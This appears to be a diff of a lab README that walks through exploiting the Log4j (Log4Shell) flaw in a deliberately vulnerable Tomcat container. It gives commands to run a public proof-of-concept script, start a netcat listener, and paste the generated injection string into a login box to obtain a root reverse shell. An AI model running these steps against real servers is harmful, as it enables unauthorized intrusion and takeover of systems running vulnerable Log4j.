@@ -1,5 +1,96 @@
-## Docker Sever go here
-Download Java SE Development kit 8u20 from: https://www.oracle.com/java/technologies/javase/javase8-archive-downloads.html#license-lightbox
+## Exploiting Log4j Vulnerable Application
+### Configuring the Vulnerable Application
+For this I used a vulnerable web application for a tomcat server in a docker container.
+
+Clone the github repository to the linux workstation in the root home folder:
+```
+git clone https://github.com/kozmer/log4j-shell-poc
+cd log4j-shell-poc
+```
+
+Remove the file `poc.py`. This is the exploit we will use on the Kali box and is not necessary here
+```
+rm poc.py
+rm requirements.txt
+```
+
+Set up docker
+```
+sudo apt install docker.io
+```
+
+Build the docker file
+```
+sudo docker build -t log4j-shell-poc
+```
+
+Run the file
+```
+sudo docker run --network host log4j-shell-poc
+```
+
+### Exploiting the Vulnerable Application
+Clone the github repository to the Kali Box in the user home folder:
+```
+git clone https://github.com/kozmer/log4j-shell-poc
+cd log4j-shell-poc
+```
+
+You will need to download the Java SE Development kit 8u20 from: https://www.oracle.com/java/technologies/javase/javase8-archive-downloads.html#license-lightbox. An oracle account is needed but it's free.
+
+Place the downloaded file into the log4j-shell-poc directory and unpack it
+```
+sudo tar -xf jdk-8u20-linux-x64.tar.gz
+```
+
+Install pip and python3. We will need this to run the exploit
+```
+sudo apt install python3
+sudo apt install pip
+```
+
+Install the requirements
+```
+pip install -r requirements.txt
+```
+
+All we need from this directory at this point is the poc.py and jdk file, so feel free to clean up a little.
+
+Before we run the exploit, lets update the verbiage to be more clear!
+I found [this modified version](https://github.com/kozmer/log4j-shell-poc/blob/99e7790c3ef7c8f106d7fb9a5a798688a942b36b/poc.py) of the poc.py file which has extra options for more versatility.
+
+Start the exploit:
+```
+sudo python3 poc.py --serversip 192.168.101 --webport 8000 --ncip 192.168.1.101 --ncport 9001
+```
+* Note: "serversip" here referes to a python server that the exploit sets up on the Kali Box. This is not the IP of the tomcat server.
+
+Start a netcat session from a new terminal 
+```
+nc -nvlp 9001
+```
+
+Open the webserver in a the browser
+```
+http://192.168.1.100:8080/
+```
+
+You may have noticed that after running the poc.py file, starting the python server, an injection command was printed. This is what we will use to exploit the box!
+![The_Payload](https://user-images.githubusercontent.com/59936853/155239908-ab6a5a5e-e7ba-4291-b3f3-02c747473bc9.PNG)
+
+Copy this command and put in the username box on the webapp:
+
+![Username](https://user-images.githubusercontent.com/59936853/155239979-393a8b2f-d5db-458c-bed9-63a541fa3ef1.PNG)
+
+Then hit the login button and watch the magic unfold:
+
+![Explit_Working](https://user-images.githubusercontent.com/59936853/155240021-ef3db612-b00d-4540-97f6-748519a1e5b9.PNG)
+
+In the netcat session you will have root privileges and the power to commit some tomfoolery.
+
+### Scanning for the Vulnerability
+
+
 
 ## Configuration with Vulnerable Tomcat Server
 ### Installing Java
